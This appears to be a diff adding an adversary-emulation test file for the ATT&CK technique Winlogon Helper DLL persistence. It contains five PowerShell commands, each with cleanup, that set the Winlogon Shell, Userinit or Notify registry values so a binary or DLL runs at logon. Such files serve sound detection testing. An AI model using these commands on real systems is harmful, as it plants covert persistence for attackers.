@@ -1,0 +1,125 @@
+technique_id: T1547.004
+name: 'Boot or Logon Autostart Execution: Winlogon Helper DLL'
+platform: windows
+tests:
+- name: Winlogon Shell Key Persistence - PowerShell
+  description: 'PowerShell code to set Winlogon shell key to execute a binary at logon
+    along with explorer.exe.
+
+
+    Upon successful execution, PowerShell will modify a registry value to execute
+    cmd.exe upon logon/logoff.'
+  command: 'Set-ItemProperty "HKCU:\Software\Microsoft\Windows NT\CurrentVersion\Winlogon\"
+    "Shell" "explorer.exe, #{binary_to_execute}" -Force
+
+    '
+  cleanup: 'Remove-ItemProperty -Path "HKCU:\Software\Microsoft\Windows NT\CurrentVersion\Winlogon\"
+    -Name "Shell" -Force -ErrorAction Ignore
+
+    '
+  input_arguments:
+    binary_to_execute:
+      description: Path of binary to execute
+      type: path
+      default: C:\Windows\System32\cmd.exe
+- name: Winlogon Userinit Key Persistence - PowerShell
+  description: 'PowerShell code to set Winlogon userinit key to execute a binary at
+    logon along with userinit.exe.
+
+
+    Upon successful execution, PowerShell will modify a registry value to execute
+    cmd.exe upon logon/logoff.'
+  command: 'Set-ItemProperty "HKCU:\Software\Microsoft\Windows NT\CurrentVersion\Winlogon\"
+    "Userinit" "Userinit.exe, #{binary_to_execute}" -Force
+
+    '
+  cleanup: 'Remove-ItemProperty -Path "HKCU:\Software\Microsoft\Windows NT\CurrentVersion\Winlogon\"
+    -Name "Userinit" -Force -ErrorAction Ignore
+
+    '
+  input_arguments:
+    binary_to_execute:
+      description: Path of binary to execute
+      type: path
+      default: C:\Windows\System32\cmd.exe
+- name: Winlogon Notify Key Logon Persistence - PowerShell
+  description: 'PowerShell code to set Winlogon Notify key to execute a notification
+    package DLL at logon.
+
+
+    Upon successful execution, PowerShell will modify a registry value to execute
+    atomicNotificationPackage.dll upon logon.
+
+
+    Please note that Winlogon Notifications have been removed as of Windows Vista
+    / Windows Server 2008 and that this test thus only applies to erlier versions
+    of Windows.'
+  command: 'New-Item "HKCU:\Software\Microsoft\Windows NT\CurrentVersion\Winlogon\Notify\AtomicRedTeam"
+    -Force
+
+    Set-ItemProperty "HKCU:\Software\Microsoft\Windows NT\CurrentVersion\Winlogon\Notify\AtomicRedTeam"
+    "DllName" "#{binary_to_execute}" -Type ExpandString -Force
+
+    Set-ItemProperty "HKCU:\Software\Microsoft\Windows NT\CurrentVersion\Winlogon\Notify\AtomicRedTeam"
+    "Logon" "#{function_to_execute}" -Force
+
+    Set-ItemProperty "HKCU:\Software\Microsoft\Windows NT\CurrentVersion\Winlogon\Notify\AtomicRedTeam"
+    "Impersonate" 1 -Type DWord -Force
+
+    Set-ItemProperty "HKCU:\Software\Microsoft\Windows NT\CurrentVersion\Winlogon\Notify\AtomicRedTeam"
+    "Asynchronous" 0 -Type DWord -Force
+
+    '
+  cleanup: 'Remove-Item "HKCU:\Software\Microsoft\Windows NT\CurrentVersion\Winlogon\Notify"
+    -Force -ErrorAction Ignore
+
+    '
+  input_arguments:
+    binary_to_execute:
+      description: Path of notification package to execute
+      type: path
+      default: C:\Windows\Temp\atomicNotificationPackage.dll
+    function_to_execute:
+      description: Function in notification package to execute
+      type: string
+      default: AtomicTestFunction
+- name: Winlogon HKLM Shell Key Persistence - PowerShell
+  description: 'PowerShell code to set Winlogon shell key to execute a binary at logon
+    along with explorer.exe.
+
+
+    Upon successful execution, PowerShell will modify a registry value to execute
+    cmd.exe upon logon/logoff.'
+  command: 'Set-ItemProperty "HKLM:\Software\Microsoft\Windows NT\CurrentVersion\Winlogon\"
+    "Shell" "explorer.exe, #{binary_to_execute}" -Force
+
+    '
+  cleanup: 'Remove-ItemProperty -Path "HKLM:\Software\Microsoft\Windows NT\CurrentVersion\Winlogon\"
+    -Name "Shell" -Force -ErrorAction Ignore
+
+    '
+  input_arguments:
+    binary_to_execute:
+      description: Path of binary to execute
+      type: path
+      default: C:\Windows\System32\cmd.exe
+- name: Winlogon HKLM Userinit Key Persistence - PowerShell
+  description: 'PowerShell code to set Winlogon userinit key to execute a binary at
+    logon along with userinit.exe.
+
+
+    Upon successful execution, PowerShell will modify a registry value to execute
+    cmd.exe upon logon/logoff.'
+  command: 'Set-ItemProperty "HKLM:\Software\Microsoft\Windows NT\CurrentVersion\Winlogon\"
+    "Userinit" "Userinit.exe, #{binary_to_execute}" -Force
+
+    '
+  cleanup: 'Remove-ItemProperty -Path "HKLM:\Software\Microsoft\Windows NT\CurrentVersion\Winlogon\"
+    -Name "Userinit" -Force -ErrorAction Ignore
+
+    '
+  input_arguments:
+    binary_to_execute:
+      description: Path of binary to execute
+      type: path
+      default: C:\Windows\System32\cmd.exe
